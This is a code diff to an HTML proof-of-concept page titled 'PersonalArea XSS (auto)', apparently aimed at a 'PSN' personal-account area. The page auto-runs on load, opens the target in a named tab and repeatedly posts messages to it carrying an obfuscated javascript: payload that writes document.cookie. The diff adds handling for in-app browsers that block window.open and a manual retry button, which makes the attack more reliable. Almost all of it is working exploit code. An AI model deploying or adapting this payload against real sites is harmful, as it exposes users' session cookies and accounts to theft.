@@ -3,12 +3,19 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>loading…</title>
-<style>body{font-family:system-ui,sans-serif;max-width:640px;margin:40px auto;padding:0 16px;line-height:1.4}</style>
+<title>PSN XSS demo</title>
+<style>
+ body{font-family:system-ui,sans-serif;max-width:720px;margin:32px auto;padding:0 16px;line-height:1.45}
+ pre{background:#111;color:#0f0;padding:12px;border-radius:6px;white-space:pre-wrap}
+ #warn{display:none;background:#ffe9a8;border:1px solid #d9a800;padding:12px 14px;border-radius:6px;margin:12px 0}
+ #btn{display:none;font-size:18px;padding:14px 22px;border-radius:8px;border:0;background:#1f6feb;color:#fff;cursor:pointer}
+</style>
 </head>
 <body>
-<h1>PersonalArea XSS (auto)</h1>
+<h2>PersonalArea XSS (auto)</h2>
+<div id="warn"><b>In-app browser detected</b> — this browser stubs <code>window.open</code> (always returns null), so the auto step cannot reach the second tab. Open this URL in Chrome to auto-run; or press the button below (real click) and it will try once more.</div>
 <pre id="log">starting…</pre>
+<button id="btn">TRY AGAIN (click)</button>
 <script>
 (function(){
   var P = "javascript:void(this[unescape('%64ocument')][unescape('%77rite')](unescape('%58%53%53%20')+this[unescape('%64ocument')][unescape('%63ookie')]))";
@@ -16,27 +23,47 @@
   var NAME = "psnwin";
   var logEl = document.getElementById('log');
   function log(s){ logEl.textContent += "\n" + s; }
+  var sentOnce = false;
+  function pump(w, tries){
+    var n = 0;
+    var iv = setInterval(function(){
+      var h = w;
+      if (!h) { try { h = window.open('', NAME); } catch(e) {} }
+      if (h) { sentOnce = true; try { h.postMessage({authToken:'x'}, '*'); } catch(e) {} }
+      if (++n > (tries||100)) clearInterval(iv);
+    }, 300);
+    return iv;
+  }
   function go(){
+    var opened = null;
     try {
       var a = document.createElement('a');
-      a.href = TARGET;
-      a.target = NAME;
+      a.href = TARGET; a.target = NAME;
       document.body.appendChild(a);
       a.click();
-      log('opened target tab (anchor target=' + NAME + ')');
+      log('anchor clicked -> target tab expects name "' + NAME + '"');
     } catch(e) { log('anchor error: ' + e); }
-    var n = 0, got = 0;
-    var iv = setInterval(function(){
-      var w = null;
-      try { w = window.open('', NAME); } catch(e) {}
-      if (w) {
-        got++;
-        try { w.postMessage({authToken:'x'}, '*'); } catch(e) {}
+    // probe for the named window handle
+    setTimeout(function(){
+      try { opened = window.open('', NAME); } catch(e) {}
+      if (opened) {
+        log('window.open("", "' + NAME + '") -> handle OK; postMessage loop started');
+        pump(opened, 100);
+      } else {
+        log('window.open("", "' + NAME + '") -> null (this browser blocks window handles)');
+        document.getElementById('warn').style.display = 'block';
+        document.getElementById('btn').style.display = 'inline-block';
+        // keep probing – some browsers return the handle later
+        pump(null, 60);
       }
-      if (++n === 10) log(got ? ('window handle OK after ' + n + ' tries; postMessage sent') : 'no window handle yet');
-      if (n > 100) { clearInterval(iv); log('done; check the ' + NAME + ' tab'); }
-    }, 300);
+    }, 800);
   }
+  document.getElementById('btn').addEventListener('click', function(){
+    var w = null;
+    try { w = window.open(TARGET, NAME); } catch(e) { log('btn error: ' + e); }
+    log('click handler window.open -> ' + (w ? 'handle OK' : 'null'));
+    if (w) pump(w, 100); else pump(null, 100);
+  });
   if (document.readyState === 'loading') document.addEventListener('DOMContentLoaded', go); else go();
 })();
 </script>
